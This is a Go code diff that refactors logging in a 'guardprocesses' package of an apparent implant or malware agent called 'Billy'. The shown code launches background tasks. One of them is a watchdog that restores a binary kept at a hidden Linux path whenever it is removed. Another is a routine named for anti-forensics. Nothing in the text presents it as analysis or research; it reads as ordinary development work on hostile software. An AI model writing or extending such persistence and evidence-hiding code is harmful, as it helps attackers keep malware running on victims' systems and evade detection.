@@ -4,8 +4,8 @@
 package guardprocesses
 
 import (
-	"Billy/agent/internal/logger"
 	"Billy/pkg/constants"
+	"log/slog"
 	"os"
 	"os/exec"
 	"path/filepath"
@@ -20,7 +20,7 @@ func newGuardProcesses() GuardProcesses {
 }
 
 func (g *linuxGuardProcesses) BackgroundTasks() {
-	logger.Info("[*] Stage 7: Launching background tasks")
+	slog.Info("[*] Stage 4: Launching background tasks")
 
 	go g.goroutine1_Watchdog()
 
@@ -28,7 +28,7 @@ func (g *linuxGuardProcesses) BackgroundTasks() {
 
 	go g.goroutine5_AntiForensics()
 
-	logger.Info("[+] All background tasks running")
+	slog.Info("[+] All background tasks running")
 }
 
 func (g *linuxGuardProcesses) goroutine1_Watchdog() {
@@ -36,7 +36,7 @@ func (g *linuxGuardProcesses) goroutine1_Watchdog() {
 		time.Sleep(30 * time.Second)
 
 		if _, err := os.Stat(constants.HiddenPath_Linux); os.IsNotExist(err) {
-			logger.Info("[!] Watchdog: Binary missing, restoring...")
+			slog.Info("[!] Watchdog: Binary missing, restoring...")
 			restoreBinary()
 		}
 	}
